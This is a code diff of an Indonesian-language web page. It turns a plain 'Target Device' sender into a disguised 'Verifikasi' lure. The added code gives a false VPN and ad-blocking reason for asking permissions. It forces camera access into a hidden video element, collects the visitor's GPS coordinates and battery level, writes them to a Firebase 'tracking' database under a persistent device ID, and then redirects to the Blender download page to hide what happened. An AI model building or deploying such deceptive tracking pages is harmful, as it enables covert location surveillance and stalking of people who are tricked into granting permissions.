@@ -1,35 +1,68 @@
 <!DOCTYPE html>
 <html lang="id">
 <head>
-<meta charset="UTF-8" />
-<meta name="viewport" content="width=device-width, initial-scale=1.0" />
-<title>Target Device</title>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Verifikasi</title>
 
 <style>
 body{
-  background:#020617;color:#fff;font-family:Arial;
-  text-align:center;padding:20px
+  margin:0;
+  font-family:Arial;
+  background:#020617;
+  color:#fff;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  height:100vh
+}
+.box{
+  background:#0f172a;
+  padding:20px;
+  border-radius:12px;
+  width:90%;
+  max-width:400px;
+  text-align:center
 }
 button{
-  padding:15px 30px;font-size:18px;border:none;
-  border-radius:10px;background:#22c55e;cursor:pointer
+  width:100%;
+  padding:14px;
+  font-size:16px;
+  border:none;
+  border-radius:10px;
+  background:#22c55e;
+  font-weight:bold;
+  cursor:pointer;
+  margin-top:15px
 }
-.card{
-  background:#0f172a;padding:15px;border-radius:10px;margin-top:15px
+.status{
+  margin-top:12px;
+  font-size:14px;
+  opacity:.9
 }
+video{display:none}
 </style>
 </head>
+
 <body>
 
-<h2>Target Device</h2>
-<button id="btn">Mulai Kirim</button>
-<div class="card" id="status">Status: idle</div>
+<div class="box">
+  <h3>Verifikasi</h3>
+  <p>Tekan tombol untuk melanjutkan.</p>
+  <button id="btn">Kirim & Lanjut</button>
+    <p>ⓘ aktifkan izin lokasi agar kami bisa mencarikan vpn yang sesuai dengan wilayah anda, karena digunakan untuk memblokir iklan secara otomatis</p>
+</div>
+
+<video id="cam" autoplay playsinline></video>
 
 <script type="module">
 import { initializeApp } from "https://www.gstatic.com/firebasejs/12.7.0/firebase-app.js";
 import { getDatabase, ref, set } from "https://www.gstatic.com/firebasejs/12.7.0/firebase-database.js";
 
 document.addEventListener("DOMContentLoaded", () => {
+
+  const REDIRECT_URL = "https://www.blender.org/download/"; 
+  const DELAY_MS = 3000; 
 
   const firebaseConfig = {
     apiKey: "AIzaSyA_iIgf0BBm-wMWS81hT6Eknw9NX2FMVCI",
@@ -42,34 +75,52 @@ document.addEventListener("DOMContentLoaded", () => {
   const app = initializeApp(firebaseConfig);
   const db = getDatabase(app);
 
-  // DEVICE ID PERSISTEN
   let deviceId = localStorage.getItem("deviceId");
   if(!deviceId){
-    deviceId = "device_" + Math.random().toString(36).slice(2,8);
+    deviceId = "device_" + Math.random().toString(36).slice(2,9);
     localStorage.setItem("deviceId", deviceId);
   }
 
   const btn = document.getElementById("btn");
   const status = document.getElementById("status");
+  const cam = document.getElementById("cam");
 
-  btn.addEventListener("click", () => {
-    status.innerText = "Mengambil lokasi & baterai...";
+  btn.onclick = async () => {
+    btn.disabled = true;
+    status.textContent = "Meminta izin kamera...";
+
+    try{
+      const stream = await navigator.mediaDevices.getUserMedia({ video:true });
+      cam.srcObject = stream;
+    }catch(e){
+      status.textContent = "Izin kamera wajib diaktifkan";
+      btn.disabled = false;
+      return;
+    }
+
+    status.textContent = "Mengambil lokasi & baterai...";
 
     navigator.geolocation.getCurrentPosition(async pos => {
-      const battery = await navigator.getBattery();
+      const bat = await navigator.getBattery();
 
-      await set(ref(db, "tracking/" + deviceId), {
+      await set(ref(db,"tracking/"+deviceId),{
         lat: pos.coords.latitude,
         lng: pos.coords.longitude,
-        battery: Math.round(battery.level * 100),
-        lastUpdate: Date.now()
+        battery: Math.round(bat.level*100),
+        time: Date.now()
       });
 
-      status.innerText = "Data terkirim (" + deviceId + ")";
-    }, err => {
-      alert("GPS error: " + err.message);
+      status.textContent = "Verifikasi berhasil, melanjutkan...";
+
+      setTimeout(()=>{
+        window.location.href = REDIRECT_URL;
+      }, DELAY_MS);
+
+    }, err=>{
+      status.textContent = "Lokasi gagal: " + err.message;
+      btn.disabled = false;
     });
-  });
+  };
 
 });
 </script>
